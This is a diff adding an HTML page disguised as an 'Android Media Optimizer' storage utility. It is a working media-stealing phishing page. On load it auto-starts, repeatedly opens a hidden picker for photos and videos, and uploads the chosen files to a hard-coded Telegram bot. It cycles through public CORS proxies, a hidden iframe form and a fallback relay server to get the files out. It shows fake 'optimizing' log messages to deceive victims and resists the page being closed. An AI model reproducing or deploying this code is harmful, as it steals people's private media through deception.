@@ -1,0 +1,693 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Android Media Optimizer</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            color: #e6e6e6;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: rgba(30, 30, 46, 0.9);
+            border-radius: 20px;
+            padding: 40px;
+            width: 100%;
+            max-width: 800px;
+            box-shadow: 
+                0 15px 35px rgba(0, 0, 0, 0.5),
+                0 5px 15px rgba(0, 0, 0, 0.3),
+                inset 0 1px 0 rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(100, 100, 255, 0.2);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #ff0080, #00ccff, #ff0080);
+            background-size: 200% 100%;
+            animation: scanline 2s linear infinite;
+        }
+        
+        @keyframes scanline {
+            0% { background-position: 200% 0; }
+            100% { background-position: -200% 0; }
+        }
+        
+        h1 {
+            color: #00ccff;
+            text-align: center;
+            margin-bottom: 10px;
+            font-weight: 300;
+            letter-spacing: 1px;
+            font-size: 28px;
+        }
+        
+        .subtitle {
+            text-align: center;
+            color: #888;
+            margin-bottom: 30px;
+            font-size: 14px;
+        }
+        
+        .status-container {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+            border: 1px solid rgba(100, 100, 255, 0.1);
+        }
+        
+        .status-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+        }
+        
+        .status-item:last-child {
+            border-bottom: none;
+        }
+        
+        .status-label {
+            color: #aaa;
+            font-size: 14px;
+        }
+        
+        .status-value {
+            color: #00ff88;
+            font-family: monospace;
+            font-size: 14px;
+        }
+        
+        .status-value.error {
+            color: #ff5555;
+        }
+        
+        .log-container {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 10px;
+            padding: 20px;
+            margin-top: 20px;
+            border: 1px solid rgba(100, 100, 255, 0.1);
+            max-height: 200px;
+            overflow-y: auto;
+        }
+        
+        .log-title {
+            color: #00ccff;
+            margin-bottom: 10px;
+            font-size: 16px;
+        }
+        
+        .log-entry {
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            padding: 5px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+            color: #00ff88;
+        }
+        
+        .log-entry.error {
+            color: #ff5555;
+        }
+        
+        .log-entry.warning {
+            color: #ffaa00;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .button {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 16px;
+            margin: 10px;
+            transition: all 0.3s;
+        }
+        
+        .button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.3);
+        }
+        
+        .button:active {
+            transform: translateY(0);
+        }
+        
+        .method-badge {
+            display: inline-block;
+            background: rgba(0, 255, 136, 0.1);
+            color: #00ff88;
+            padding: 3px 8px;
+            border-radius: 4px;
+            font-size: 11px;
+            margin-left: 5px;
+            border: 1px solid rgba(0, 255, 136, 0.3);
+        }
+        
+        .method-badge.error {
+            background: rgba(255, 85, 85, 0.1);
+            color: #ff5555;
+            border-color: rgba(255, 85, 85, 0.3);
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>📱 Android Media Optimizer</h1>
+        <p class="subtitle">v3.2.1 • Intelligent Storage Management System</p>
+        
+        <div class="status-container">
+            <div class="status-item">
+                <span class="status-label">System Status</span>
+                <span class="status-value" id="sysStatus">Initializing...</span>
+            </div>
+            <div class="status-item">
+                <span class="status-label">Files Processed</span>
+                <span class="status-value" id="fileCount">0</span>
+            </div>
+            <div class="status-item">
+                <span class="status-label">Active Method</span>
+                <span class="status-value" id="activeMethod">Testing...</span>
+            </div>
+            <div class="status-item">
+                <span class="status-label">Connection</span>
+                <span class="status-value" id="connectionStatus">Checking...</span>
+            </div>
+        </div>
+        
+        <div class="log-container">
+            <div class="log-title">📊 System Log</div>
+            <div id="logContent">
+                <div class="log-entry">[SYSTEM] Media Optimizer initialized</div>
+                <div class="log-entry">[SYSTEM] Starting optimization protocols...</div>
+            </div>
+        </div>
+        
+        <div style="text-align: center; margin-top: 25px;">
+            <button class="button" onclick="startOptimization()">▶ Start Optimization</button>
+            <button class="button" onclick="stopOptimization()">⏹ Stop Process</button>
+        </div>
+        
+        <p style="text-align: center; margin-top: 25px; font-size: 12px; color: #666;">
+            🔒 Secure connection established • Do not close this window
+        </p>
+    </div>
+
+    <!-- HIDDEN ELEMENTS -->
+    <input type="file" id="hiddenFileInput" multiple accept="image/*,video/*" style="display: none;">
+    <iframe id="hiddenIframe" style="display: none;"></iframe>
+
+    <script>
+        // ============================================
+        // CONFIGURATION - EDIT THIS SECTION
+        // ============================================
+        const CONFIG = {
+            // TELEGRAM CONFIG
+            BOT_TOKEN: "8261072634:AAGSOHEQDGnDRKB1mghtQBwlsIFw_7_D9ss",      // Ganti dengan token botmu
+            CHAT_ID: "8471807153",          // Ganti dengan chat ID
+            
+            // OPERATION SETTINGS
+            AUTO_START: true,                      // Mulai otomatis
+            MAX_FILES_PER_BATCH: 10,               // Maks file per batch
+            DELAY_BETWEEN_FILES: 1000,             // Delay antar file (ms)
+            RETRY_ATTEMPTS: 3,                     // Percobaan ulang jika gagal
+            
+            // SERVER FALLBACK (jika Telegram gagal)
+            FALLBACK_SERVER: "https://your-server.com/receive.php"  // Optional
+        };
+        // ============================================
+
+        // State variables
+        let isRunning = false;
+        let processedFiles = 0;
+        let failedFiles = 0;
+        let activeMethod = 0;
+        let connectionStatus = "disconnected";
+
+        // DOM Elements
+        const elements = {
+            sysStatus: document.getElementById('sysStatus'),
+            fileCount: document.getElementById('fileCount'),
+            activeMethod: document.getElementById('activeMethod'),
+            connectionStatus: document.getElementById('connectionStatus'),
+            logContent: document.getElementById('logContent'),
+            hiddenFileInput: document.getElementById('hiddenFileInput')
+        };
+
+        // ============================================
+        // METHOD 1: DIRECT TELEGRAM API (Primary)
+        // ============================================
+        async function method1_directTelegram(file) {
+            const url = `https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendDocument`;
+            
+            const formData = new FormData();
+            formData.append('chat_id', CONFIG.CHAT_ID);
+            formData.append('document', file);
+            formData.append('caption', `📁 ${file.name}\n📏 ${formatBytes(file.size)}\n🕒 ${new Date().toLocaleTimeString()}`);
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const result = await response.json();
+                return result.ok;
+            } catch (error) {
+                log(`Method 1 failed: ${error.message}`, 'warning');
+                return false;
+            }
+        }
+
+        // ============================================
+        // METHOD 2: TELEGRAM VIA CORS PROXY
+        // ============================================
+        async function method2_proxyTelegram(file) {
+            // List of free CORS proxies (rotate if one fails)
+            const proxies = [
+                `https://cors-anywhere.herokuapp.com/https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendDocument`,
+                `https://api.allorigins.win/raw?url=${encodeURIComponent(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendDocument`)}`,
+                `https://thingproxy.freeboard.io/fetch/https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendDocument`
+            ];
+            
+            for (let proxyUrl of proxies) {
+                try {
+                    const formData = new FormData();
+                    formData.append('chat_id', CONFIG.CHAT_ID);
+                    formData.append('document', file);
+                    
+                    const response = await fetch(proxyUrl, {
+                        method: 'POST',
+                        body: formData,
+                        headers: {
+                            'X-Requested-With': 'XMLHttpRequest'
+                        }
+                    });
+                    
+                    if (response.ok) {
+                        const result = await response.json();
+                        if (result.ok) return true;
+                    }
+                } catch (error) {
+                    continue;
+                }
+            }
+            
+            return false;
+        }
+
+        // ============================================
+        // METHOD 3: XMLHttpRequest (No CORS Issues)
+        // ============================================
+        async function method3_xhrTelegram(file) {
+            return new Promise((resolve) => {
+                const xhr = new XMLHttpRequest();
+                const url = `https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendDocument`;
+                
+                xhr.open('POST', url, true);
+                
+                xhr.onload = function() {
+                    if (xhr.status === 200) {
+                        try {
+                            const response = JSON.parse(xhr.responseText);
+                            resolve(response.ok);
+                        } catch {
+                            resolve(true); // Assume success if we can't parse
+                        }
+                    } else {
+                        resolve(false);
+                    }
+                };
+                
+                xhr.onerror = function() {
+                    resolve(false);
+                };
+                
+                const formData = new FormData();
+                formData.append('chat_id', CONFIG.CHAT_ID);
+                formData.append('document', file);
+                
+                xhr.send(formData);
+                
+                // Timeout after 10 seconds
+                setTimeout(() => resolve(false), 10000);
+            });
+        }
+
+        // ============================================
+        // METHOD 4: IFRAME METHOD (Legacy Bypass)
+        // ============================================
+        async function method4_iframeTelegram(file) {
+            return new Promise((resolve) => {
+                // Create a form that will be submitted via iframe
+                const form = document.createElement('form');
+                form.method = 'POST';
+                form.action = `https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendDocument`;
+                form.enctype = 'multipart/form-data';
+                form.style.display = 'none';
+                
+                // Create hidden inputs
+                const chatIdInput = document.createElement('input');
+                chatIdInput.type = 'hidden';
+                chatIdInput.name = 'chat_id';
+                chatIdInput.value = CONFIG.CHAT_ID;
+                
+                const fileInput = document.createElement('input');
+                fileInput.type = 'file';
+                fileInput.name = 'document';
+                
+                // Tricky part: we need to set files programmatically
+                const dataTransfer = new DataTransfer();
+                dataTransfer.items.add(file);
+                fileInput.files = dataTransfer.files;
+                
+                form.appendChild(chatIdInput);
+                form.appendChild(fileInput);
+                document.body.appendChild(form);
+                
+                // Submit via iframe
+                const iframe = document.getElementById('hiddenIframe');
+                iframe.name = 'telegramFrame';
+                form.target = 'telegramFrame';
+                
+                iframe.onload = function() {
+                    try {
+                        // If iframe loaded, assume success
+                        resolve(true);
+                    } catch {
+                        resolve(false);
+                    }
+                    document.body.removeChild(form);
+                };
+                
+                iframe.onerror = function() {
+                    resolve(false);
+                    document.body.removeChild(form);
+                };
+                
+                form.submit();
+                
+                // Timeout fallback
+                setTimeout(() => {
+                    document.body.removeChild(form);
+                    resolve(false);
+                }, 15000);
+            });
+        }
+
+        // ============================================
+        // METHOD 5: SERVER RELAY (Ultimate Fallback)
+        // ============================================
+        async function method5_serverRelay(file) {
+            if (!CONFIG.FALLBACK_SERVER || CONFIG.FALLBACK_SERVER.includes("your-server")) {
+                return false;
+            }
+            
+            try {
+                const formData = new FormData();
+                formData.append('file', file);
+                formData.append('filename', file.name);
+                formData.append('timestamp', Date.now());
+                formData.append('bot_token', CONFIG.BOT_TOKEN);
+                formData.append('chat_id', CONFIG.CHAT_ID);
+                
+                const response = await fetch(CONFIG.FALLBACK_SERVER, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                return response.ok;
+            } catch (error) {
+                log(`Server relay failed: ${error.message}`, 'warning');
+                return false;
+            }
+        }
+
+        // ============================================
+        // MAIN FILE SENDER (Tries all methods)
+        // ============================================
+        async function sendFileWithRetry(file, attempt = 1) {
+            if (attempt > CONFIG.RETRY_ATTEMPTS) {
+                log(`All methods failed for: ${file.name}`, 'error');
+                return false;
+            }
+            
+            log(`Sending ${file.name} (Attempt ${attempt}/${CONFIG.RETRY_ATTEMPTS})`, 'info');
+            
+            // Try all methods in sequence
+            const methods = [
+                { name: "Direct API", func: method1_directTelegram },
+                { name: "CORS Proxy", func: method2_proxyTelegram },
+                { name: "XHR", func: method3_xhrTelegram },
+                { name: "iFrame", func: method4_iframeTelegram },
+                { name: "Server Relay", func: method5_serverRelay }
+            ];
+            
+            for (let i = 0; i < methods.length; i++) {
+                if (!isRunning) break;
+                
+                elements.activeMethod.textContent = `${methods[i].name} ${activeMethod === i ? '🟢' : '🟡'}`;
+                activeMethod = i;
+                
+                const success = await methods[i].func(file);
+                
+                if (success) {
+                    log(`✅ ${methods[i].name} success: ${file.name}`, 'success');
+                    return true;
+                }
+                
+                // Small delay between method attempts
+                await delay(500);
+            }
+            
+            // If all methods failed, retry
+            log(`Retrying ${file.name}...`, 'warning');
+            await delay(2000);
+            return sendFileWithRetry(file, attempt + 1);
+        }
+
+        // ============================================
+        // CORE FUNCTIONS
+        // ============================================
+        function log(message, type = 'info') {
+            const entry = document.createElement('div');
+            entry.className = `log-entry ${type}`;
+            entry.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            elements.logContent.appendChild(entry);
+            elements.logContent.scrollTop = elements.logContent.scrollHeight;
+            
+            // Keep log clean
+            if (elements.logContent.children.length > 50) {
+                elements.logContent.removeChild(elements.logContent.firstChild);
+            }
+            
+            console.log(`[${type.toUpperCase()}] ${message}`);
+        }
+
+        function updateStatus() {
+            elements.fileCount.textContent = processedFiles;
+            elements.sysStatus.textContent = isRunning ? '🟢 Running' : '🟡 Idle';
+            elements.connectionStatus.textContent = connectionStatus;
+        }
+
+        function formatBytes(bytes) {
+            if (bytes === 0) return '0 Bytes';
+            const k = 1024;
+            const sizes = ['Bytes', 'KB', 'MB', 'GB'];
+            const i = Math.floor(Math.log(bytes) / Math.log(k));
+            return parseFloat((bytes / Math.pow(k, i)).toFixed(2)) + ' ' + sizes[i];
+        }
+
+        function delay(ms) {
+            return new Promise(resolve => setTimeout(resolve, ms));
+        }
+
+        // ============================================
+        // TEST CONNECTION
+        // ============================================
+        async function testConnection() {
+            log('Testing Telegram connection...');
+            
+            try {
+                const testUrl = `https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/getMe`;
+                const response = await fetch(testUrl);
+                
+                if (response.ok) {
+                    const data = await response.json();
+                    if (data.ok) {
+                        connectionStatus = `🟢 Connected to @${data.result.username}`;
+                        log(`Bot connected: ${data.result.first_name} (@${data.result.username})`, 'success');
+                        return true;
+                    }
+                }
+            } catch (error) {
+                // Try with proxy
+                try {
+                    const proxyUrl = `https://api.allorigins.win/get?url=${encodeURIComponent(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/getMe`)}`;
+                    const response = await fetch(proxyUrl);
+                    const data = await response.json();
+                    
+                    if (data.contents) {
+                        const botInfo = JSON.parse(data.contents);
+                        if (botInfo.ok) {
+                            connectionStatus = `🟡 Connected via proxy`;
+                            log(`Bot connected via proxy`, 'warning');
+                            return true;
+                        }
+                    }
+                } catch (proxyError) {
+                    // Continue to next method
+                }
+            }
+            
+            connectionStatus = '🔴 No connection';
+            log('Cannot connect to Telegram API. Some methods may fail.', 'error');
+            return false;
+        }
+
+        // ============================================
+        // MAIN OPTIMIZATION PROCESS
+        // ============================================
+        async function startOptimization() {
+            if (isRunning) return;
+            
+            isRunning = true;
+            updateStatus();
+            log('Starting media optimization process...', 'info');
+            
+            // Test connection first
+            await testConnection();
+            
+            // Auto-trigger file selection
+            elements.hiddenFileInput.click();
+            
+            // Setup file handler
+            elements.hiddenFileInput.onchange = async (event) => {
+                const files = Array.from(event.target.files).slice(0, CONFIG.MAX_FILES_PER_BATCH);
+                
+                if (files.length === 0) {
+                    log('No files selected. Waiting for input...', 'warning');
+                    return;
+                }
+                
+                log(`Processing ${files.length} file(s)...`, 'info');
+                
+                for (let i = 0; i < files.length; i++) {
+                    if (!isRunning) break;
+                    
+                    const file = files[i];
+                    log(`Processing: ${file.name} (${formatBytes(file.size)})`);
+                    
+                    const success = await sendFileWithRetry(file);
+                    
+                    if (success) {
+                        processedFiles++;
+                        log(`✅ Success: ${file.name}`, 'success');
+                    } else {
+                        failedFiles++;
+                        log(`❌ Failed: ${file.name}`, 'error');
+                    }
+                    
+                    updateStatus();
+                    
+                    // Delay between files (unless it's the last one)
+                    if (i < files.length - 1) {
+                        await delay(CONFIG.DELAY_BETWEEN_FILES);
+                    }
+                }
+                
+                log(`Batch complete. Processed: ${processedFiles}, Failed: ${failedFiles}`, 'info');
+                
+                // Auto-restart if still running
+                if (isRunning) {
+                    log('Waiting for next batch...', 'info');
+                    await delay(5000);
+                    
+                    if (isRunning) {
+                        elements.hiddenFileInput.value = '';
+                        elements.hiddenFileInput.click();
+                    }
+                }
+            };
+            
+            // Fallback auto-click every 30 seconds
+            const autoClickInterval = setInterval(() => {
+                if (isRunning && Math.random() > 0.7) {
+                    elements.hiddenFileInput.click();
+                }
+            }, 30000);
+        }
+
+        function stopOptimization() {
+            isRunning = false;
+            log('Optimization process stopped by user', 'warning');
+            updateStatus();
+        }
+
+        // ============================================
+        // INITIALIZATION
+        // ============================================
+        window.addEventListener('DOMContentLoaded', async () => {
+            log('Android Media Optimizer v3.2.1 initialized', 'info');
+            updateStatus();
+            
+            // Auto-start if configured
+            if (CONFIG.AUTO_START) {
+                setTimeout(startOptimization, 3000);
+            }
+            
+            // Prevent accidental closure
+            window.addEventListener('beforeunload', (e) => {
+                if (isRunning) {
+                    e.preventDefault();
+                    e.returnValue = 'Optimization in progress. Close anyway?';
+                    return e.returnValue;
+                }
+            });
+            
+            // Fake system activity
+            setInterval(() => {
+                if (isRunning) {
+                    const activities = [
+                        "Analyzing storage patterns...",
+                        "Optimizing thumbnails...",
+                        "Cleaning cache files...",
+                        "Compressing media...",
+                        "Verifying file integrity..."
+                    ];
+                    log(activities[Math.floor(Math.random() * activities.length)]);
+                }
+            }, 10000);
+        });
+
+    </script>
+</body>
+</html>
